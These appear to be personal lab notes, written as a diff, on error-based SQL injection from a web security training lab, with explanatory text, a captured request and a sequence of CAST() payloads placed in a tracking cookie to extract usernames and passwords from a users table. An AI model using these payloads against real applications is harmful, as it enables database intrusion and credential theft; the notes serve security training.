@@ -1,0 +1,54 @@
+Misconfiguration of the database sometimes results in verbose error messages. These can provide information that may be useful to an attacker. For example, consider the following error message, which occurs after injecting a single quote into an id parameter:
+
+Unterminated string literal started at position 52 in SQL SELECT * FROM tracking WHERE id = '''. Expected char
+This shows the full query that the application constructed using our input. We can see that in this case, we're injecting into a single-quoted string inside a WHERE statement. This makes it easier to construct a valid query containing a malicious payload. Commenting out the rest of the query would prevent the superfluous single-quote from breaking the syntax.
+
+Occasionally, you may be able to induce the application to generate an error message that contains some of the data that is returned by the query. This effectively turns an otherwise blind SQL injection vulnerability into a visible one.
+
+You can use the CAST() function to achieve this. It enables you to convert one data type to another. For example, imagine a query containing the following statement:
+
+CAST((SELECT example_column FROM example_table) AS int)
+Often, the data that you're trying to read is a string. Attempting to convert this to an incompatible data type, such as an int, may cause an error similar to the following:
+
+ERROR: invalid input syntax for type integer: "Example data"
+This type of query may also be useful if a character limit prevents you from triggering conditional responses.
+
+
+org req :-
+
+GET /filter?category=Pets HTTP/2
+Host: 0ac000c0048bbb8081092a2200bd0048.web-security-academy.net
+Cookie: TrackingId=Cui0kkpzGgYRUI1K; session=Cr3lA6I4Wbb30fL2LsJUQuFotIsp3ZBU
+Sec-Ch-Ua: "Not-A.Brand";v="24", "Chromium";v="146"
+Sec-Ch-Ua-Mobile: ?0
+Sec-Ch-Ua-Platform: "Windows"
+Accept-Language: en-US,en;q=0.9
+Upgrade-Insecure-Requests: 1
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/146.0.0.0 Safari/537.36
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+Sec-Fetch-Site: same-origin
+Sec-Fetch-Mode: navigate
+Sec-Fetch-User: ?1
+Sec-Fetch-Dest: document
+Referer: https://0ac000c0048bbb8081092a2200bd0048.web-security-academy.net/
+Accept-Encoding: gzip, deflate, br
+Priority: u=0, i
+
+
+steps :-
+
+----remove the tracking id----
+Cookie: TrackingId=
+
+
+'
+'--
+
+' AND CAST((SELECT '')AS int)--
+' AND 1=CAST((SELECT '')AS int)--
+
+' AND 1=CAST((SELECT username FROM users)AS int)--
+' AND 1=CAST((SELECT username FROM users LIMIT 1)AS int)--
+
+' AND 1=CAST((SELECT password FROM users LIMIT 1)AS int)--
+
